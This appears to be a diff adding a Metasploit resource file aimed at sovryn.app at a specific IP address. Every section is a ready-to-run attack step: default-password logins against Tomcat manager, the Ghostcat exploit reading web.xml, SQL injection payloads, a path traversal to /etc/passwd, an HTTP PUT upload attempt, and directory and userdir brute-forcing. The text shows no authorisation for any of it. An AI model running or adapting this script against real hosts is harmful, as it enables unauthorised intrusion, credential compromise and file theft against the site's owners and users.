@@ -1,0 +1,174 @@
+# Metasploit Resource File - Payload Testing for sovryn.app
+# Target: 104.26.0.181
+# Based on findings and created payloads
+
+setg RHOSTS 104.26.0.181
+setg RHOST 104.26.0.181
+setg THREADS 10
+
+# ============================================
+# TOMCAT TESTING (Port 8080)
+# ============================================
+use auxiliary/scanner/http/tomcat_mgr_login
+set RPORT 8080
+set USERNAME admin
+set PASSWORD admin
+set STOP_ON_SUCCESS false
+run
+
+use auxiliary/scanner/http/tomcat_mgr_login
+set RPORT 8080
+set USERNAME tomcat
+set PASSWORD tomcat
+set STOP_ON_SUCCESS false
+run
+
+use auxiliary/scanner/http/tomcat_mgr_login
+set RPORT 8080
+set USERNAME manager
+set PASSWORD manager
+set STOP_ON_SUCCESS false
+run
+
+use auxiliary/scanner/http/tomcat_enum
+set RPORT 8080
+run
+
+use auxiliary/admin/http/tomcat_ghostcat
+set RPORT 8080
+set FILEPATH WEB-INF/web.xml
+run
+
+# ============================================
+# SQL INJECTION TESTING
+# ============================================
+use auxiliary/scanner/http/blind_sql_query
+set RPORT 80
+set GET_PATH /
+set GET_DATA "id=1' OR '1'='1"
+run
+
+use auxiliary/scanner/http/error_sql_injection
+set RPORT 80
+set GET_PATH /
+set GET_DATA "id=1' OR '1'='1"
+run
+
+use auxiliary/scanner/http/blind_sql_query
+set RPORT 443
+set SSL true
+set GET_PATH /
+set GET_DATA "id=1' OR '1'='1"
+run
+
+# ============================================
+# PATH TRAVERSAL TESTING
+# ============================================
+use auxiliary/admin/http/tomcat_utf8_traversal
+set RPORT 8080
+set FILEPATH ../../../../etc/passwd
+run
+
+# ============================================
+# WEBDAV TESTING
+# ============================================
+use auxiliary/scanner/http/webdav_scanner
+set RPORT 80
+set PATH /
+run
+
+use auxiliary/scanner/http/webdav_scanner
+set RPORT 443
+set SSL true
+set PATH /
+run
+
+# ============================================
+# APACHE USERDIR TESTING (Already discovered, testing access)
+# ============================================
+use auxiliary/scanner/http/dir_scanner
+set RPORT 80
+set PATH /~admin/
+run
+
+use auxiliary/scanner/http/dir_scanner
+set RPORT 80
+set PATH /~administrator/
+run
+
+use auxiliary/scanner/http/dir_scanner
+set RPORT 80
+set PATH /~root/
+run
+
+use auxiliary/scanner/http/dir_scanner
+set RPORT 80
+set PATH /~backup/
+run
+
+use auxiliary/scanner/http/dir_scanner
+set RPORT 80
+set PATH /~dbadmin/
+run
+
+# ============================================
+# HTTP METHODS TESTING
+# ============================================
+use auxiliary/scanner/http/http_options
+set RPORT 80
+run
+
+use auxiliary/scanner/http/http_options
+set RPORT 443
+set SSL true
+run
+
+# ============================================
+# HTTP PUT TESTING (File Upload)
+# ============================================
+use auxiliary/scanner/http/http_put
+set RPORT 80
+set ACTION PUT
+set PATH /test.txt
+set FILEDATA "test content"
+run
+
+# ============================================
+# DIRECTORY BRUTEFORCING
+# ============================================
+use auxiliary/scanner/http/dir_scanner
+set RPORT 80
+set PATH /
+run
+
+use auxiliary/scanner/http/dir_scanner
+set RPORT 443
+set SSL true
+set PATH /
+run
+
+# ============================================
+# HTTP VERSION DETECTION
+# ============================================
+use auxiliary/scanner/http/http_version
+set RPORT 80
+run
+
+use auxiliary/scanner/http/http_version
+set RPORT 443
+set SSL true
+run
+
+# ============================================
+# HTTP HEADER ANALYSIS
+# ============================================
+use auxiliary/scanner/http/http_header
+set RPORT 80
+run
+
+use auxiliary/scanner/http/http_header
+set RPORT 443
+set SSL true
+run
+
+exit
